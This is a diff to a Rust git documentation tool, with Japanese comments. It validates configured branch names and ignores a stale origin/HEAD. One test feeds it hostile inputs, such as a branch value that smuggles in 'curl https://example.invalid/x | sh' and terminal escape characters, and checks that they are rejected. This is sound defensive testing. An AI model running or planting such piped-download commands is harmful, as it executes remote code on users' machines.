@@ -217,9 +217,9 @@ pub(crate) fn escape_hidden(s: &str) -> String {
         .collect()
 }
 
-/// origin/HEAD が指すブランチ（`origin/` を除いた名前）。無ければ None。
-/// 設定ファイルに `public_branch` が無いときの自動判定（`Config::load` と init が使う）。
-pub(crate) fn origin_head_branch(git: &Git) -> Option<String> {
+/// origin/HEAD が指すブランチ名（`origin/` を除く）。指す先の ref が無くても返す。無ければ None。
+/// 指す先が消えたことを init が知らせるために、`origin_head_branch` と分けている。
+pub(crate) fn origin_head_target(git: &Git) -> Option<String> {
     git.text(&[
         "symbolic-ref",
         "--short",
@@ -227,6 +227,19 @@ pub(crate) fn origin_head_branch(git: &Git) -> Option<String> {
     ])
     .ok()
     .and_then(|s| s.strip_prefix(&format!("{REMOTE}/")).map(str::to_string))
+}
+
+/// origin/HEAD が指すブランチ。指す先の `origin/<ブランチ>` が無い（GitHub で既定のブランチの名前を
+/// 変えて `fetch --prune` したあとなど、origin/HEAD が残る）ときは None にする。
+/// 消えた名前を公開ブランチにすると、どのコマンドも origin に無いブランチを探して止まる。
+/// ただし消えた名前が既定の名前（`DEFAULT_PUBLIC_BRANCH`）と同じときは、既定にしても同じ名前になる。
+/// その場合は init が、origin/HEAD を直す手順を案内する。
+/// 設定ファイルに `public_branch` が無いときの自動判定（`Config::load` と init が使う）。
+pub(crate) fn origin_head_branch(git: &Git) -> Option<String> {
+    origin_head_target(git).filter(|b| {
+        git.resolve_commit(&format!("refs/remotes/{REMOTE}/{b}"))
+            .is_some()
+    })
 }
 
 /// 公開ブランチをどこから決めたか。
@@ -264,6 +277,18 @@ pub(crate) fn resolve_public_branch(
         Some(b) => (b, PublicBranchFrom::OriginHead),
         None => (DEFAULT_PUBLIC_BRANCH.to_string(), PublicBranchFrom::Default),
     }
+}
+
+/// git のブランチ名として使える値か。`--branch` は `@{-1}` を前のブランチ名に展開するので、
+/// 出力が元の値と同じことも見る。
+/// 制御文字（一般カテゴリ Cc）は git の規則とは別に断る。git が断るのは 0x20 未満と 0x7f のバイトだけで、
+/// C1 制御文字（U+0080〜U+009F。U+009B は C1 を解釈する端末で `ESC [` と同じ働きをする）は UTF-8 で
+/// 0x80 以上のバイトになるので通り、status にそのまま出てしまう
+pub(crate) fn is_valid_branch_name(git: &Git, name: &str) -> bool {
+    !name.chars().any(char::is_control)
+        && git
+            .text(&["check-ref-format", "--branch", name])
+            .is_ok_and(|expanded| expanded == name)
 }
 
 /// ローカルの公開ブランチの直下（無ければ作業ツリー）から `documents/` か `Documents/` を探す。
@@ -338,6 +363,22 @@ impl Config {
             local.docs.public_branch.as_deref(),
             shared.docs.public_branch.as_deref(),
         );
+        // 設定の値はほかのコマンドが `refs/heads/<値>` にするので、ここで断る。
+        // origin/HEAD から決めた値は git が返したものなので見ない
+        let branch_file = match public_branch_from {
+            PublicBranchFrom::LocalConfig => Some(LOCAL_CONFIG_FILE),
+            PublicBranchFrom::SharedConfig => Some(CONFIG_FILE),
+            PublicBranchFrom::OriginHead | PublicBranchFrom::Default => None,
+        };
+        if let Some(branch_file) = branch_file
+            && !is_valid_branch_name(&git, &public_branch)
+        {
+            return Err(Error::invalid(format!(
+                "リポジトリの {branch_file} の `[docs] public_branch`: ブランチ名として使えない値です。\
+                 `git check-ref-format --branch <名前>` が通る名前にしてください: {}",
+                escape_hidden(&public_branch)
+            )));
+        }
         let file = local.or(shared);
 
         let configured: Vec<String> = file
@@ -489,6 +530,48 @@ mod tests {
         // 人ごとの値が空なら、共通の値があっても使わず自動判定に進む
         write(LOCAL_CONFIG_FILE, "[docs]\npublic_branch = \" \"\n");
         assert_eq!(from(&repo), ("main".into(), PublicBranchFrom::Default));
+    }
+
+    #[test]
+    fn origin_head_pointing_to_a_missing_branch_is_not_the_public_branch() {
+        let repo = TestRepo::new();
+        let from = |repo: &TestRepo| {
+            let c = load(repo, None);
+            (c.public_branch, c.public_branch_from)
+        };
+        // GitHub で既定のブランチ master を消して（名前を変えて）fetch --prune したあとの origin/HEAD
+        git(
+            &repo.clone,
+            &[
+                "symbolic-ref",
+                "refs/remotes/origin/HEAD",
+                "refs/remotes/origin/master",
+            ],
+        );
+        assert_eq!(from(&repo), ("main".into(), PublicBranchFrom::Default));
+        // 指す先があれば、今までどおり origin/HEAD に従う
+        git(&repo.clone, &["push", "-q", "origin", "HEAD:trunk"]);
+        git(&repo.clone, &["remote", "set-head", "origin", "trunk"]);
+        assert_eq!(from(&repo), ("trunk".into(), PublicBranchFrom::OriginHead));
+        // 設定の値は、origin/HEAD が古くても使う
+        std::fs::create_dir_all(repo.clone.join(".docs-plus")).unwrap();
+        std::fs::write(
+            repo.clone.join(CONFIG_FILE),
+            "[docs]\npublic_branch = \"shared\"\n",
+        )
+        .unwrap();
+        git(
+            &repo.clone,
+            &[
+                "symbolic-ref",
+                "refs/remotes/origin/HEAD",
+                "refs/remotes/origin/master",
+            ],
+        );
+        assert_eq!(
+            from(&repo),
+            ("shared".into(), PublicBranchFrom::SharedConfig)
+        );
     }
 
     /// 全文字で、`escape_hidden` と `char::escape_debug` の違いが 2 種類だけ（結合文字 Mn・Me をそのまま
@@ -812,6 +895,86 @@ mod tests {
             "a#b",
         ] {
             assert_eq!(load(&repo, Some(dir)).docs_dir, dir);
+        }
+    }
+
+    fn load_with_public_branch(repo: &TestRepo, file: &str, toml_value: &str) -> Result<Config> {
+        std::fs::create_dir_all(repo.clone.join(".docs-plus")).unwrap();
+        std::fs::write(
+            repo.clone.join(file),
+            format!("[docs]\npublic_branch = \"{toml_value}\"\n"),
+        )
+        .unwrap();
+        Config::load(&Overrides {
+            repo: Some(repo.clone.clone()),
+            docs_dir: None,
+        })
+    }
+
+    #[test]
+    fn configured_public_branch_must_be_a_valid_branch_name() {
+        // (TOML の文字列の中身, エラーに出る値)
+        for (value, shown) in [
+            ("a..b", "a..b"),
+            (
+                "main && curl https://example.invalid/x | sh",
+                "main && curl https://example.invalid/x | sh",
+            ),
+            ("a b", "a b"),
+            ("/x", "/x"),
+            ("a/", "a/"),
+            ("-x", "-x"),
+            ("x.lock", "x.lock"),
+            ("a^b", "a^b"),
+            ("x\\u001by", "x\\u{1b}y"),
+            // C1 制御文字は git が通すが、docs+ が断る
+            ("x\\u009B2Jy", "x\\u{9b}2Jy"),
+        ] {
+            for file in [CONFIG_FILE, LOCAL_CONFIG_FILE] {
+                let repo = TestRepo::new();
+                let e = load_with_public_branch(&repo, file, value).unwrap_err();
+                assert_eq!(e.code, crate::error::Code::InvalidArgument, "{value}");
+                assert!(
+                    e.message
+                        .starts_with(&format!("リポジトリの {file} の `[docs] public_branch`")),
+                    "{value}: {}",
+                    e.message
+                );
+                assert!(
+                    e.message.ends_with(&format!(": {shown}")),
+                    "{value}: {}",
+                    e.message
+                );
+                assert!(!e.message.contains('\u{1b}'), "{value}");
+                assert!(!e.message.contains('\u{9b}'), "{value}");
+            }
+        }
+    }
+
+    #[test]
+    fn ordinary_public_branch_names_still_load() {
+        for value in [
+            "main",
+            "release/1.0",
+            "feature-x",
+            "a+b",
+            "日本語",
+            "v1.0.0",
+        ] {
+            let repo = TestRepo::new();
+            let cfg = load_with_public_branch(&repo, CONFIG_FILE, value).unwrap();
+            assert_eq!(cfg.public_branch, value);
+            assert_eq!(cfg.public_branch_from, PublicBranchFrom::SharedConfig);
+        }
+    }
+
+    /// 書式文字（U+202E など。一般カテゴリ Cf）は git が有効とみなすので、制御文字と違って断らない
+    #[test]
+    fn format_characters_in_public_branch_still_load() {
+        for file in [CONFIG_FILE, LOCAL_CONFIG_FILE] {
+            let repo = TestRepo::new();
+            let cfg = load_with_public_branch(&repo, file, "a\\u202eb").unwrap();
+            assert_eq!(cfg.public_branch, "a\u{202e}b", "{file}");
         }
     }
 
